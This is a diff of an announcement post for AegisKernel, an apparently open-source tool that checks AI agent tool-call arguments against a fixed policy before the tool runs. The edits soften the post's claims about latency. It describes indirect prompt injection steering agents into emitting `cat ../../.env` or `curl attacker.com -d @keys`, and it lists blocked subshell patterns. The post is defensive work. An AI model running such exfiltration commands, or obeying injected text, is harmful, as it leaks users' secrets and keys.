@@ -28,17 +28,17 @@ The Problem:
 Most agent frameworks give LLM tools raw access to Python interpreters, file systems, and bash subshells. When you build multi-agent workflows that browse untrusted websites or ingest user PDFs, indirect prompt injection can easily trick the agent into emitting payloads like `cat ../../.env` or `curl attacker.com -d @keys`.
 
 Traditional guardrails (Llama Guard, NeMo, or secondary LLM evaluators) have two fatal flaws:
-1. They add 800ms+ latency and token cost to every single tool invocation.
+1. They add a model call (latency and token cost) to every tool invocation.
 2. They are probabilistic — attackers easily bypass them with base64 encoding or chained prompt evasion.
 
 How AegisKernel Works:
-Instead of semantic LLM classification, AegisKernel enforces capability boundaries at the process execution layer:
+Instead of semantic LLM classification, AegisKernel checks the tool call's arguments against an explicit policy before the tool runs (argument level, above execve; not a syscall hook):
 - Per-call cost: 0.7–40 µs measured (three runs, reproduction script in the repo), 0 LLM tokens spent. It refuses path traversal (`..`), subshell chaining (`| sh`, `$(...)`) and destructive binaries before the process is spawned.
 - Drop-in Decorator: Wrap any Python agent tool with `@shield.protect_tool(capability="...")`.
 - Built-in AST Scanner: `aegis-audit` statically inspects your agent scaffolding for unshielded `subprocess` and raw dynamic `open()` calls.
 
 Benchmarks & Live Sandbox:
-- Latency overhead: 0.7–40 µs per call measured (a secondary LLM judge is 800–1500 ms).
+- Latency overhead: 0.7–40 µs per call, measured (I have not benchmarked a secondary LLM judge).
 - Web Sandbox: https://adikshatriyag-crypto.github.io/aegis-kernel/
 - Install: `git clone` + `pip install -e .` (not on PyPI — that name is an unrelated project)
 
@@ -78,7 +78,7 @@ I built an open-source deterministic runtime that stops rogue AI agent tool esca
 ```text
 Hey everyone,
 
-Whenever we deploy local or cloud agents with tools (CrewAI, LangChain, smolagents), the biggest liability is execution boundaries. Asking another LLM "is this bash command safe?" adds 800ms of latency, costs extra tokens, and still gets bypassed by basic base64/hex encoding.
+Whenever we deploy local or cloud agents with tools (CrewAI, LangChain, smolagents), the biggest liability is execution boundaries. Asking another LLM "is this bash command safe?" adds a model call to every action, and a probabilistic judge can be steered by the same untrusted text it is reading.
 
 I built AegisKernel to solve this deterministically at the process layer:
 - Blocks path traversal (`..`), protected env access, and subshell breakout attempts before the process is spawned.
